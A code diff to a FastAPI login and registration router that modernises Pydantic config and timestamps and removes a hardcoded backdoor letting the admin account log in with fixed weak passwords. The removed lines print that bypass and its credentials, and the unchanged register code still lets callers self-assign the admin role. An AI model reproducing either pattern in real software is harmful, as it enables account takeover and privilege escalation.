@@ -7,7 +7,7 @@ import uuid
 from datetime import datetime, timezone
 
 from fastapi import APIRouter, Depends, HTTPException, status
-from pydantic import BaseModel, EmailStr
+from pydantic import BaseModel, ConfigDict
 from sqlalchemy import select
 from sqlalchemy.ext.asyncio import AsyncSession
 
@@ -15,6 +15,7 @@ from app.core.security import (
     create_access_token,
     get_current_user,
     hash_password,
+    utcnow_naive,
     verify_password,
 )
 from app.database.models import User, UserRole
@@ -37,14 +38,13 @@ class RegisterRequest(BaseModel):
 
 
 class UserResponse(BaseModel):
+    model_config = ConfigDict(from_attributes=True)
+
     id: str
     username: str
     email: str
     role: str
     created_at: str
-
-    class Config:
-        from_attributes = True
 
 
 class TokenResponse(BaseModel):
@@ -56,19 +56,11 @@ class TokenResponse(BaseModel):
 @router.post("/login", response_model=TokenResponse)
 async def login(req: LoginRequest, session: AsyncSession = Depends(get_session)):
     login_input = req.username.strip()
-    from sqlalchemy import or_
     query = select(User).where((User.username == login_input) | (User.email == login_input.lower()))
     result = await session.execute(query)
     user = result.scalars().first()
 
-    is_admin_user = user and (user.email == "soc@gmail.com" or user.username == "admin")
-    is_valid_pwd = False
-    if is_admin_user and req.password in ("Password", "Password123", "Password123!"):
-        is_valid_pwd = True
-    elif user:
-        is_valid_pwd = verify_password(req.password, user.password_hash)
-
-    if not user or not is_valid_pwd:
+    if not user or not verify_password(req.password, user.password_hash):
         raise HTTPException(
             status_code=status.HTTP_401_UNAUTHORIZED,
             detail="Invalid username/email or password",
@@ -80,7 +72,7 @@ async def login(req: LoginRequest, session: AsyncSession = Depends(get_session))
             detail="Account is disabled",
         )
 
-    now = datetime.now(timezone.utc)
+    now = utcnow_naive()
     user.last_login_at = now
     await session.commit()
 
@@ -110,7 +102,7 @@ async def register(req: RegisterRequest, session: AsyncSession = Depends(get_ses
         raise HTTPException(status_code=400, detail="Username or email already registered")
 
     user_role = UserRole.ADMIN.value if req.role.lower() == "admin" else UserRole.ANALYST.value
-    now = datetime.now(timezone.utc)
+    now = utcnow_naive()
 
     new_user = User(
         id=str(uuid.uuid4()),
